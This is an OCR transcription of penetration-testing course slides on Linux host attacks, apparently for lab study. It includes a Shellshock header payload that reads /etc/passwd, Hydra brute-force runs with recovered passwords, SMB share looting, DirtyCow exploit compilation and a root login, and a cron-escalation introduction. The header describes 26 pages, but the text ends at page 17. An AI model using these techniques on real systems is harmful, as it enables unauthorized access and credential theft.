@@ -1,0 +1,1307 @@
+SOURCE: /Users/aniketpandey/Desktop/ejpt/originals/module4.1.2.pdf
+TITLE: 4.1.2-Host & Network Penetration Testing: System/Host Based Attacks(linux)
+PAGES: 26
+EMBEDDED SCREENSHOTS: 47 (pdfimages num 0-46)
+TEXT LAYER: only the repeated title and page numbers; all content read from the screenshots by OCR
+        (grayscale full-frame psm3, right-panel crop psm6, red-channel psm3 for coloured console text,
+        and 2x-upscale psm6 for small diagram images) plus pixel checks where OCR was garbled.
+FORMAT: one PAGE n section per PDF page, one [n] block per screenshot in page order.
+
+OMITTED (not learning content): video player bar and timestamps, browser tab strip / URL bar /
+bookmarks / extension icons, terminal window title bars and tab strips, desktop panels, and all INE
+branding that appears as a watermark on the slides (`xINE`, `JINE&`, `ATNIGE`/`AINE EXPERTS AT MAKING
+YOU AN EXPERT`). Also omitted: three repeated `cat: write error: Broken pipe` lines at the top of
+page 13 (a shell-pipe artefact of the suggester script), shell tab-completion echoes, and the block
+cursor that sits at the end of most typed command lines.
+
+CORRECTIONS / RECONSTRUCTION (OCR was wrong or the slide is cut; each fix was verified against the
+pixels):
+- p1  The stray `°` after "penetration tester." is a cursor artefact and is dropped.
+- p2  The slide is cut at the bottom edge; the cut is marked rather than completed. The same slide
+      appears in full on p3.
+- p4  `--script-args "http-shellshock.uri=/getting.cgi"` — the line wraps after `/gettin` and
+      continues `cgi"` in the screenshot; it is joined here.
+- p4  `malicious HTTP headers` (space restored).
+- p4  `if (this.readyState == 4 && this.status == 200)` — the source has `&&`; OCR dropped one `&`.
+- p5  Two-panel HTTP capture rendered as paired numbered columns. Response rows 6 and 7 are blank in
+      the original; the `/etc/passwd` lines are that response's body (rows 8-27).
+- p6  `anon'` login name restored (`anon’`); `1 of 1 target successfully completed, 7 valid
+      passwords found`.
+- p6/p7/p8  hydra `[STATUS]` counters rendered as real times (`00:01h`, `00:02h`, `00:03h`,
+      `00:04h`); OCR had produced `0@:@1h` etc.
+- p7  `Hydra v9.0`, `(1:7/p:50)`, and `[WARNING] The session file ./hydra.restore was written.
+      Type "hydra -R" to resume session.`
+- p8  `hydra -l admin` (lowercase `-l` for a single login name); timestamps `2022-01-02`.
+- p8  SMBMap permissions column assigned per row from the screenshot's row positions
+      (shawn READ, WRITE / nancy READ ONLY / admin READ, WRITE / IPC$ NO ACCESS).
+- p9  `ls` for OCR's `1s`; `blocks of size 1024` for OCR's `blocks of tsize 1024`.
+- p9  smbclient `dir` listings: the `.` and `..` entries are restored (OCR dropped the dots).
+- p9  Both flags pixel-verified: `a1157f23d040fb4bc6f9a7277de65bf7` (all lowercase) and
+      `2727069bc058053bd561ce372721c92e`.
+- p9  enum4linux help: `-l` for LDAP (OCR `-1`), `-R range`, `-K n`, `-S get sharelist`. The tool's
+      own spelling slips (`opion`, `Impies`, `consective`) are kept as printed.
+- p10 SIDs restored to `S-1-22-2-*`, `S-1-22-1-*` and `S-1-5-32-*`. Both `[I] Found new SID:`
+      blocks list `S-1-5-32` — pixel-confirmed, not a transcription slip. The
+      `===== ( section ) =====` separators are present in the image and are reproduced.
+- p13 `Download URL:` (OCR produced `PEMEIERMURE` / `DERM`), `.el7` for OCR's `.e17`, and the
+      `Tags:` brackets. Long lines run past the window's right edge; those are marked.
+- p14/p15/p16.  `ls` for OCR's `1s`/`16`.
+- p15 The first visible line of the terminal is the ssh-keygen command with the `ssh` host-key error
+      beneath it; reproduced in reading order exactly as shown.
+- p17/p18 `/etc/passwd` and `/etc/shadow` line spacing normalised only; field values unchanged.
+- p18 `-rw-------` for OCR's `-Pw-------`; `ls -al` for `1s -al`; `sudo -l` for `sudo -1`.
+      `bash: whaomi: command not found` is kept — that is the typo typed in the screenshot.
+- p19 Flag pixel-verified: `697914df7a07bb9b718c8ed258150164`. Crontab line read from pixels:
+      `*/01 * * * *    sh /usr/local/share/copy.sh`.
+- p21 `file welcome`: interpreter path `/lib64/ld-linux-x86-64.so.2`, BuildID lowercased to
+      `199bc8fd6e66e29f770cdc98ece1b95484f34ffca`. The `strings` dump is reduced to the entries that
+      carry lesson content (`setuid`, `system`, `greetings`, `welcome.c`, libc/loader imports); the
+      remaining ELF/compiler artefacts are elided and marked inline.
+- p21 `uid=0(root) gid=999(student) groups=999(student)`.
+- p22 The `$n` hashing-algorithm table is rendered in a very low-contrast style that OCR could not
+      read at all; the four rows ($1 MD5, $2 Blowfish, $5 SHA-256, $6 SHA-512) were read from pixels.
+- p23 `2022-01-03 01:16 UTC`, MAC `02:42:C0:2C:9C:03`.
+- p23/p24/p25/p26 msf prompt module names (`unix/ftp/proftpd_133c_backdoor`,
+      `post/linux/gather/hashdump`, `auxiliary/analyze/crack_linux`) recovered from the red-channel
+      OCR pass; `+0000` timezone for OCR's `+@0e0`.
+- p24 `[-] Error:` — the module's multi-line base64 stager payload is elided and marked inline;
+      OCR of a ~2 KB base64 blob is not reliable enough to reproduce character for character. The
+      surrounding command, the decode chain and the `Output: "[1] 38"` line are reproduced.
+- p24/p26 Root hash read from pixels: `$6$sgewtGbw$ihhoUYASuXTh7Dmw0adpC7a3fBGkf9hkOQCfFBQRMIF8/0w6g/
+      Mh4jMWJ0yEFiZyqVQhZ4.vuS8XOyq.hLQBb.` (shown unwrapped in the body). The terminal font renders
+      `0` and `O` almost identically, so those two characters in this 86-character hash follow the
+      clearest of the two screenshots that show it; every other character is unambiguous.
+- p24 The scrolled `search hashdump` results table is cut off at the left edge of the window in the
+      screenshot; rows 11-17 are reproduced as visible, with their wrapped descriptions joined.
+- p26 `set SHA512 true` / `SHA512 => true` / `sha512crypt` (OCR read `SHAS12` and `shaSi2crypt`
+      throughout); `[*] No md5crypt found to crack`; `[+] Post module execution completed`.
+
+================================================================================
+PAGE 1
+================================================================================
+
+[1]
+
+Frequently Exploited Linux Services
+
+Linux is a free and open source operating system that is comprised of the Linux kernel, which was
+developed by Linus Torvalds, and the GNU toolkit, which is a collection of software and utilities that
+was started and developed by Richard Stallman.
+
+This combination of open source software is what makes up the Linux OS as a whole, and it is
+commonly referred to as GNU/Linux.
+
+Linux has various use cases, however, it is typically deployed as a server operating system. For this
+reason, there are specific services and protocols that will typically be found running on a Linux server.
+
+These services provide an attacker with an access vector that they can utilize to gain access to a
+target host.
+
+Having a good understanding of what these services are, how they work and their potential
+vulnerabilities is a vitally important skill to have as a penetration tester.
+
+
+================================================================================
+PAGE 2
+================================================================================
+
+[1]
+
+Frequently Exploited Linux Services
+
+| Protocol/Service        | Ports             | Purpose                                                                                                    |
+|-------------------------|-------------------|------------------------------------------------------------------------------------------------------------|
+| Apache Web Server       | TCP ports 80/443  | Free and open source cross-platform web server released under the Apache License 2.0. Apache accounts for over 80% of web servers globally. |
+| SSH (Secure Shell)      | TCP ports 22      | SSH is a cryptographic remote access protocol that is used to remotely access and control systems over an unsecured network. SSH was developed as a secure successor to telnet. |
+| FTP (File Transfer Protocol) | TCP port 21  | FTP (File Transfer Protocol) is a protocol that uses TCP port 21 and is used to facilitate file sharing between a server and client/clients and vice versa. |
+| SAMBA                   | TCP port 445      | Samba is the Linux implementation of SMB, and allows Windows systems to access Linux shares and devices. |
+
+[2]
+
+CVE-2014-6271 - Shellshock
+
+- The Shellshock vulnerability is caused by a vulnerability in Bash, whereby Bash
+  mistakenly executes trailing commands after a series of characters: () { :; };
+
+- This vulnerability only affects Linux as Windows does not use utilize Bash as it
+  is not a *Nix based operating system.
+
+- In the context of remote exploitation, Apache web servers configured to run CGI
+  scripts or .sh scripts are also vulnerable to this attack.
+
+- CGI (Common Gateway Interface) scripts are used by Apache to execute
+
+[screenshot cut off here — the rest of this bullet and the slide continue on the next page]
+
+
+================================================================================
+PAGE 3
+================================================================================
+
+[1]
+
+CVE-2014-6271 - Shellshock
+
+- The Shellshock vulnerability is caused by a vulnerability in Bash, whereby Bash
+  mistakenly executes trailing commands after a series of characters: () { :; };
+
+- This vulnerability only affects Linux as Windows does not use utilize Bash as it
+  is not a *Nix based operating system.
+
+- In the context of remote exploitation, Apache web servers configured to run CGI
+  scripts or .sh scripts are also vulnerable to this attack.
+
+- CGI (Common Gateway Interface) scripts are used by Apache to execute
+  arbitrary commands on the Linux system, after which the output is displayed to
+  the client.
+
+[2]
+
+Shellshock Exploitation
+
+In order to exploit this vulnerability, you will need to locate an input vector or script
+that allows you to communicate with Bash.
+
+In the context of an Apache web server, we can utilize any legitimate CGI scripts
+accessible on the web server.
+
+Whenever a CGI script is executed, the web server will initiate a new process and
+run the CGI script with Bash.
+
+This vulnerability can be exploited both manually and automatically with the use of
+an MSF exploit module.
+
+
+================================================================================
+PAGE 4
+================================================================================
+
+[1]
+
+view-source:http://192.24.241.3/
+
+<!DOCTYPE html>
+<html>
+<head>
+<style>
+body {
+background-image: url('static/images/background.jpg');
+background-repeat: no-repeat;
+background-attachment: fixed;
+background-position: center;
+
+}
+</style>
+<script>
+setInterval(function() {
+var xhttp = new XMLHttpRequest();
+xhttp.onreadystatechange = function() {
+if (this.readyState == 4 && this.status == 200) {
+document.getElementById("output").innerHTML = this.responseText;
+}
+
+
+xhttp.open("GET", "/gettime.cgi", true);
+xhttp.send();
+}, 1000);
+</script>
+</head>
+<body>
+<div style="position: fixed; top:67%; left:40%" id="output" ></div>
+</body>
+</html>
+
+[2]
+
+root@attackdefense:~# nmap -sV 192.24.241.3 --script=http-shellshock --script-args "http-shellshock.uri=/gettin
+cgi"
+Starting Nmap 7.70 ( https://nmap.org ) at 2022-01-02 04:10 IST
+Nmap scan report for target-1 (192.24.241.3)
+Host is up (0.000011s latency).
+Not shown: 999 closed ports
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.6 ((Unix))
+|_http-server-header: Apache/2.4.6 (Unix)
+| http-shellshock:
+|   VULNERABLE:
+|   HTTP Shellshock vulnerability
+|     State: VULNERABLE (Exploitable)
+|     IDs:  CVE:CVE-2014-6271
+|     This web application might be affected by the vulnerability known as Shellshock. It seems the server
+|     is executing commands injected via malicious HTTP headers.
+|
+|     Disclosure date: 2014-09-24
+|     References:
+|       http://www.openwall.com/lists/oss-security/2014/09/24/10
+|       http://seclists.org/oss-sec/2014/q3/685
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2014-7169
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2014-6271
+MAC Address: 02:42:C0:18:F1:03 (Unknown)
+
+
+================================================================================
+PAGE 5
+================================================================================
+
+[1]
+
+Request                                                                Response
+
+1  GET /gettime.cgi HTTP/1.1                                           1  HTTP/1.1 200 OK
+2  Host: 192.24.241.3                                                  2  Date: Sat, 01 Jan 2022 22:43:46 GMT
+3  User-Agent: () { :; }; echo; echo; /bin/bash -c 'cat /etc/passwd'   3  Server: Apache/2.4.6 (Unix)
+4  Accept: text/html, application/xhtml+xml, application/xml;q=0.9,   4  Connection: close
+   */*;q=0.8
+5  Accept-Language: en-US,en;q=0.5                                    5  Content-Length: 957
+6  Accept-Encoding: gzip, deflate                                     6
+7  Connection: close                                                  7
+8  Upgrade-Insecure-Requests: 1                                       8  root:x:0:0:root:/root:/bin/bash
+9  Cache-Control: max-age=0                                           9  daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+10                                                                    10 bin:x:2:2:bin:/bin:/usr/sbin/nologin
+                                                                      11 sys:x:3:3:sys:/dev:/usr/sbin/nologin
+                                                                      12 sync:x:4:65534:sync:/bin:/bin/sync
+                                                                      13 games:x:5:60:games:/usr/games:/usr/sbin/nologin
+                                                                      14 man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+                                                                      15 lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+                                                                      16 mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+                                                                      17 news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+                                                                      18 uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+                                                                      19 proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+                                                                      20 www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+                                                                      21 backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+                                                                      22 list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+                                                                      23 irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+                                                                      24 gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+                                                                      25 nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+                                                                      26 libuuid:x:100:101::/var/lib/libuuid:
+                                                                      27 syslog:x:101:104::/home/syslog:/bin/false
+
+[2]
+
+Exploiting FTP
+
+FTP (File Transfer Protocol) is a protocol that uses TCP port 21 and is used to
+facilitate file sharing between a server and client/clients.
+
+It is also frequently used as a means of transferring files to and from the
+directory of a web server.
+
+FTP authentication requires a username and password combination. As a result,
+we can perform a brute-force attack on the FTP server in order to identify
+legitimate credentials.
+
+In some cases, FTP servers may be configured to allow anonymous access,
+which consequently allows anyone to access to the FTP server without
+providing any legitimate credentials.
+
+
+================================================================================
+PAGE 6
+================================================================================
+
+[1]
+
+root@attackdefense:~# hydra -L /usr/share/metasploit-framework/data/wordlists/common_users.txt -P /usr/share/
+metasploit-framework/data/wordlists/unix_passwords.txt 192.93.66.3 -t 4 ftp
+Hydra v8.8 (c) 2019 by van Hauser/THC - Please do not use in military or secret service organizations, or for
+illegal purposes.
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2022-01-01 23:13:09
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 7063 login tries (1:7/p:1009), ~1766 tries per task
+[DATA] attacking ftp://192.93.66.3:21/
+[21][ftp] host: 192.93.66.3   login: sysadmin   password: 654321
+[21][ftp] host: 192.93.66.3   login: rooty   password: qwerty
+[21][ftp] host: 192.93.66.3   login: demo   password: butterfly
+[STATUS] 3052.00 tries/min, 3052 tries in 00:01h, 4011 to do in 00:02h, 4 active
+[21][ftp] host: 192.93.66.3   login: auditor   password: chocolate
+[21][ftp] host: 192.93.66.3   login: anon'   password: purple
+[21][ftp] host: 192.93.66.3   login: administrator   password: tweety
+[STATUS] 3027.50 tries/min, 6055 tries in 00:02h, 1008 to do in 00:01h, 4 active
+[21][ftp] host: 192.93.66.3   login: diag   password: tigger
+1 of 1 target successfully completed, 7 valid passwords found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2022-01-01 23:15:27
+root@attackdefense:~#
+
+root@attackdefense:~#
+
+[2]
+
+Exploiting SSH
+
+SSH (Secure Shell) is a remote administration protocol that offers encryption and is the successor
+to Telnet.
+
+It is typically used for remote access to servers and systems.
+
+SSH uses TCP port 22 by default, however, like other services, it can be configured to use any
+other open TCP port.
+
+SSH authentication can be configured in two ways:
+  o Username & password authentication
+  o Key based authentication
+
+In the case of username and password authentication, we can perform a brute-force attack on
+the SSH server in order to identify legitimate credentials and consequently gain access to the
+target system.
+
+
+================================================================================
+PAGE 7
+================================================================================
+
+[1]
+
+root@attackdefense:~# hydra -L /usr/share/metasploit-framework/data/wordlists/common_users.txt -P /usr/share/
+metasploit-framework/data/wordlists/common_passwords.txt 192.156.211.3 -t 4 ssh
+Hydra v9.0 (c) 2019 by van Hauser/THC - Please do not use in military or secret service organizations, or for
+illegal purposes.
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2022-01-01 23:55:07
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 350 login tries (1:7/p:50), ~88 tries per task
+[DATA] attacking ssh://192.156.211.3:22/
+[22][ssh] host: 192.156.211.3   login: sysadmin   password: hailey
+[STATUS] 74.00 tries/min, 74 tries in 00:01h, 276 to do in 00:04h, 4 active
+[22][ssh] host: 192.156.211.3   login: rooty   password: pineapple
+[22][ssh] host: 192.156.211.3   login: demo   password: butterfly1
+[STATUS] 62.33 tries/min, 187 tries in 00:03h, 163 to do in 00:03h, 4 active
+[22][ssh] host: 192.156.211.3   login: auditor   password: xbox360
+[22][ssh] host: 192.156.211.3   login: anon'   password: 741852963
+[WARNING] The session file ./hydra.restore was written. Type "hydra -R" to resume session.
+root@attackdefense:~#
+
+[2]
+
+Exploiting SAMBA
+
+- SMB (Server Message Block) is a network file sharing protocol that is used to
+  facilitate the sharing of files and peripherals between computers on a local
+  network (LAN).
+
+- SMB uses port 445 (TCP). However, originally, SMB ran on top of NetBIOS
+  using port 139.
+
+- Samba is the Linux implementation of SMB, and allows Windows systems to
+  access Linux shares and devices.
+
+
+================================================================================
+PAGE 8
+================================================================================
+
+[1]
+
+Exploiting SAMBA
+
+SAMBA utilizes username and password authentication in order to obtain access to the server or
+a network share.
+
+We can perform a brute-force attack on the SAMBA server in order to obtain legitimate
+credentials.
+
+After obtaining legitimate credentials, we can use a utility called SMBMap in order to enumerate
+SAMBA share drives, list the contents of the shares as well as download files and execute
+remote commands on the target.
+
+We can also utilize a tool called smbclient. smbclient is a client that is part of the SAMBA
+software suite. It communicates with a LAN Manager server, offering an interface similar to that
+of the ftp program. It can be used to download files from the server to the local machine, upload
+files from the local machine to the server as well as retrieve directory information from the
+server.
+
+[2]
+
+root@attackdefense:~# hydra -l admin -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt 192.56.47.3 smb
+Hydra v8.8 (c) 2019 by van Hauser/THC - Please do not use in military or secret service organizations, or for illegal purposes.
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2022-01-02 21:57:48
+[INFO] Reduced number of tasks to 1 (smb does not like parallel connections)
+[DATA] max 1 task per 1 server, overall 1 task, 1009 login tries (1:1/p:1009), ~1009 tries per task
+[DATA] attacking smb://192.56.47.3:445/
+[445][smb] host: 192.56.47.3   login: admin   password: password1
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2022-01-02 21:57:49
+
+root@attackdefense:~#
+
+[3]
+
+root@attackdefense:~# smbmap -H 192.56.47.3 -u admin -p password1
+[+] Finding open SMB ports....
+[+] User SMB session establishd on 192.56.47.3...
+[+] IP: 192.56.47.3:445        Name: target-1
+        Disk                                                    Permissions
+        ----                                                    -----------
+        shawn                                                   READ, WRITE
+        nancy                                                   READ ONLY
+        admin                                                   READ, WRITE
+        IPC$                                                    NO ACCESS
+
+
+================================================================================
+PAGE 9
+================================================================================
+
+[1]
+
+smb: \dir\> exit
+
+root@attackdefense:~# ls
+README  flag  tools  wordlists
+
+root@attackdefense:~# cat flag
+a1157f23d040fb4bc6f9a7277de65bf7
+
+root@attackdefense:~# smbclient //192.56.47.3/admin -U admin
+Enter WORKGROUP\admin's password:
+Try "help" to get a list of possible commands.
+smb: \> dir
+  .                                   D        0  Sun Jan  2 21:59:05 2022
+  ..                                  D        0  Tue Nov 27 19:25:12 2018
+  hidden                              D        0  Tue Nov 27 19:25:12 2018
+
+                1981832052 blocks of size 1024. 201827764 blocks available
+smb: \> cd hidden\
+smb: \hidden\> dir
+  .                                   D        0  Tue Nov 27 19:25:12 2018
+  ..                                  D        0  Sun Jan  2 21:59:05 2022
+  flag.tar.gz                         N      151  Tue Nov 27 19:25:12 2018
+
+                1981832052 blocks of size 1024. 201827760 blocks available
+smb: \hidden\> get flag.tar.gz
+getting file \hidden\flag.tar.gz of size 151 as flag.tar.gz (1510000.0 KiloBytes/sec) (average inf KiloBytes/sec)
+smb: \hidden\> exit
+root@attackdefense:~# ls
+README  flag  flag.tar.gz  tools  wordlists
+root@attackdefense:~# rm flag
+root@attackdefense:~# tar xzf flag.tar.gz
+root@attackdefense:~# ls
+README  flag  flag.tar.gz  tools  wordlists
+root@attackdefense:~# cat flag
+2727069bc058053bd561ce372721c92e
+root@attackdefense:~#
+
+[2]
+
+Copyright (C) 2011 Mark Lowe (mrl@portcullis-security.com)
+
+Simple wrapper around the tools in the samba package to provide similar
+functionality to enum.exe (formerly from www.bindview.com). Some additional
+features such as RID cycling have also been added for convenience.
+
+Usage: ./enum4linux.pl [options] ip
+
+Options are (like "enum"):
+   -U        get userlist
+   -M        get machine list*
+   -S        get sharelist
+   -P        get password policy information
+   -G        get group and member list
+   -d        be detailed, applies to -U and -S
+   -u user   specify username to use (default "")
+   -p pass   specify password to use (default "")
+
+The following options from enum.exe aren't implemented: -L, -N, -D, -f
+
+Additional options:
+   -a        Do all simple enumeration (-U -S -G -P -r -o -n -i).
+             This opion is enabled if you don't provide any other options.
+   -h        Display this help message and exit
+   -r        enumerate users via RID cycling
+   -R range  RID ranges to enumerate (default: 500-550,1000-1050, implies -r)
+   -K n      Keep searching RIDs until n consective RIDs don't correspond to
+             a username.  Impies RID range ends at 999999. Useful
+             against DCs.
+   -l        Get some (limited) info via LDAP 389/TCP (for DCs only)
+   -s file   brute force guessing for share names
+   -k user   User(s) that exists on remote system (default: administrator,guest,krbtgt,domain admins,root,bin,none)
+             Used to get sid with "lookupsid known_username"
+
+================================================================================
+PAGE 10
+================================================================================
+
+[1]
+
+root@INE~# enum4linux -r -u "admin" -p "password1" demo.ine.local
+Starting enum4linux v0.9.1 ( http://labs.portcullis.co.uk/application/enum4linux/ ) on Mon Jul 8 12:46:51 2024
+
+ ========================== ( Target Information ) ===========================
+
+Target ........... demo.ine.local
+RID Range ........ 500-550,1000-1050
+Username ......... 'admin'
+Password ......... 'password1'
+Known Usernames .. administrator, guest, krbtgt, domain admins, root, bin, none
+
+ ==================== ( Enumerating Workgroup/Domain on demo.ine.local ) ====================
+
+[+] Got domain/workgroup name: RECONLABS
+
+ ==================== ( Session Check on demo.ine.local ) ====================
+
+[+] Server demo.ine.local allows sessions using username 'admin', password 'password1'
+
+ =================== ( Getting domain SID for demo.ine.local ) ===================
+
+Domain Name: RECONLABS
+Domain Sid: (NULL SID)
+
+[+] Can't determine if host is part of domain or part of a workgroup
+
+[I] Found new SID:
+S-1-5-32
+
+[I] Found new SID:
+S-1-5-32
+
+[+] Enumerating users using SID S-1-22-2 and logon username 'admin', password 'password1'
+
+S-1-22-2-1000 Unix Group\admins (Domain Group)
+S-1-22-2-1001 Unix Group\Maintainer (Domain Group)
+S-1-22-2-1002 Unix Group\Reserved (Domain Group)
+S-1-22-2-1003 Unix Group\Testing (Domain Group)
+
+[+] Enumerating users using SID S-1-22-1 and logon username 'admin', password 'password1'
+
+S-1-22-1-1000 Unix User\shawn (Local User)
+S-1-22-1-1001 Unix User\jane (Local User)
+S-1-22-1-1002 Unix User\nancy (Local User)
+S-1-22-1-1003 Unix User\admin (Local User)
+
+[+] Enumerating users using SID S-1-5-32 and logon username 'admin', password 'password1'
+
+S-1-5-32-544 BUILTIN\Administrators (Local Group)
+S-1-5-32-545 BUILTIN\Users (Local Group)
+
+
+================================================================================
+PAGE 11
+================================================================================
+
+[1]
+
+Linux Kernel Exploitation
+
+Kernel exploits on Linux will typically target vulnerabilities In the Linux kernel
+to execute arbitrary code in order to run privileged system commands or to
+obtain a system shell.
+
+This process will differ based on the Kernel version and distribution being
+targeted and the kernel exploit being used.
+
+Privilege escalation on Linux systems will typically follow the following
+methodology:
+  - Identifying kernel vulnerabilities
+  - Downloading, compiling and transferring kernel exploits onto the target
+    system.
+
+[2]
+
+Tools & Environment
+
+Linux-Exploit-Suggester - This tool is designed to assist in detecting security
+deficiencies for given Linux kernel/Linux-based machine. It assesses (using heuristics
+methods) the exposure of the given kernel on every publicly known Linux kernel
+exploit.
+
+  - GitHub: https://github.com/mzet-/linux-exploit-suggester
+
+
+================================================================================
+PAGE 12
+================================================================================
+
+[1]
+
+meterpreter > sysinfo
+Computer     : 10.10.10.15
+OS           : Ubuntu 12.04 (Linux 3.2.0-23-generic)
+Architecture : x64
+BuildTuple   : i486-linux-musl
+Meterpreter  : x86/linux
+
+meterpreter > getuid
+Server username: www-data
+
+meterpreter > shell
+Process 4113 created.
+Channel 3 created.
+/bin/bash -i
+bash: no job control in this shell
+www-data@ubuntu:/tmp$ groups www-data
+groups www-data
+www-data : www-data
+www-data@ubuntu:/tmp$
+
+
+================================================================================
+PAGE 13
+================================================================================
+
+[1]
+
+[+] [CVE-2016-5195] dirtycow
+
+   Details: https://github.com/dirtycow/dirtycow.github.io/wiki/VulnerabilityDetails
+   Exposure: highly probable
+   Tags: debian=7|8,RHEL=5{kernel: 2.6.(18|24|33)-*},RHEL=6{kernel:2.6.32-*|3.(0|2|6|8|10).*|2.6.33.9-rt31},RHEL=
+   7{kernel:3.10.0-*|4.2.0-0.21.el7},[ ubuntu=16.04|14.04|12.04 ]
+   Download URL: https://www.exploit-db.com/download/40611
+   Comments: For RHEL/CentOS see exact vulnerable versions here: https://access.redhat.com/sites/default/files/r
+   h-cve-2016-5195_5.sh
+
+[+] [CVE-2016-5195] dirtycow 2
+
+   Details: https://github.com/dirtycow/dirtycow.github.io/wiki/VulnerabilityDetails
+   Exposure: highly probable
+   Tags: debian=7|8,RHEL=5|6|7,[ ubuntu=14.04|12.04 ],ubuntu=10.04{kernel:2.6.32-21-generic},ubuntu=16.04{kernel
+   :4.4.0-21-generic}
+   Download URL: https://www.exploit-db.com/download/40839
+   ext-url: https://www.exploit-db.com/download/40847
+   Comments: For RHEL/CentOS see exact vulnerable versions here: https://access.redhat.com/sites/default/files/r
+   h-cve-2016-5195_5.sh
+
+[+] [CVE-2013-2094] perf_swevent
+
+[lines continue below the bottom of the window]
+
+
+================================================================================
+PAGE 14
+================================================================================
+
+[1]
+
+kali@kali ~/Downloads
+> $ mv 40839.c dirty.c
+renamed '40839.c' -> 'dirty.c'
+
+kali@kali ~/Downloads
+> $ ls
+dirty.c
+
+kali@kali ~/Downloads
+> $ gcc -pthread dirty.c -o dirty -lcrypt
+
+kali@kali ~/Downloads
+> $ ls
+dirty  dirty.c
+
+kali@kali ~/Downloads
+> $
+
+
+================================================================================
+PAGE 15
+================================================================================
+
+[1]
+
+ssh-keygen -f "/home/kali/.ssh/known_hosts" -R "10.10.10.15"
+Host key for 10.10.10.15 has changed and you have requested strict checking.
+Host key verification failed.
+
+kali@kali ~/Downloads
+> $ ssh-keygen -f "/home/kali/.ssh/known_hosts" -R "10.10.10.15"
+# Host 10.10.10.15 found: line 6
+/home/kali/.ssh/known_hosts updated.
+Original contents retained as /home/kali/.ssh/known_hosts.old
+
+kali@kali ~/Downloads
+> $ ssh firefart@10.10.10.15
+The authenticity of host '10.10.10.15 (10.10.10.15)' can't be established.
+ECDSA key fingerprint is SHA256:G8HZXu6SUrixt/obia/CU1TgdJK9JaFKXwulm6uUrbQ.
+This key is not known by any other names
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '10.10.10.15' (ECDSA) to the list of known hosts.
+firefart@10.10.10.15's password:
+
+Welcome to Ubuntu 12.04 LTS (GNU/Linux 3.2.0-23-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com/
+New release '14.04.6 LTS' available.
+Run 'do-release-upgrade' to upgrade to it.
+
+Last login: Mon May 11 11:47:26 2020
+firefart@ubuntu:~# sudo apt-get update
+sudo: unknown user: root
+
+[2]
+
+Cron Jobs
+
+Linux implements task scheduling through a utility called Cron.
+
+Cron is a time-based service that runs applications, scripts and other commands
+repeatedly on a specified schedule.
+
+An application, or script that has been configured to be run repeatedly with Cron
+is known as a Cron job. Cron can be used to automate or repeat a wide variety of
+functions on a system, from daily backups to system upgrades and patches.
+
+The crontab file is a configuration file that is used by the Cron utility to store and
+track Cron jobs that have been created.
+
+
+================================================================================
+PAGE 16
+================================================================================
+
+[1]
+
+Cron Jobs
+
+Linux implements task scheduling through a utility called Cron.
+
+Cron is a time-based service that runs applications, scripts and other commands
+repeatedly on a specified schedule.
+
+An application, or script that has been configured to be run repeatedly with Cron
+is known as a Cron job. Cron can be used to automate or repeat a wide variety of
+functions on a system, from daily backups to system upgrades and patches.
+
+The crontab file is a configuration file that is used by the Cron utility to store and
+track Cron jobs that have been created.
+
+[2]
+
+Exploiting Misconfigured Cron Jobs
+
+- Cron jobs can also be run as any user on the system, this is a very important
+  factor to keep an eye on as we will be targeting Cron jobs that have been
+  configured to be run as the "root" user.
+
+- This is primarily because, any script or command that is run by a Cron job will
+  run as the root user and will consequently provide us with root access.
+
+- In order to elevate our privileges, we will need to find and identify cron jobs
+  scheduled by the root user or the files being processed by the cron job.
+
+
+================================================================================
+PAGE 17
+================================================================================
+
+[1]
+
+student@attackdefense:~$ whoami
+student
+student@attackdefense:~$ groups student
+student : student
+student@attackdefense:~$ cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/var/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+_apt:x:100:65534::/nonexistent:/usr/sbin/nologin
+student:x:999:999:student:/home/app:/bin/sh
+student@attackdefense:~$
+
+[2]
+
+student@attackdefense:~$ crontab -l
+no crontab for student
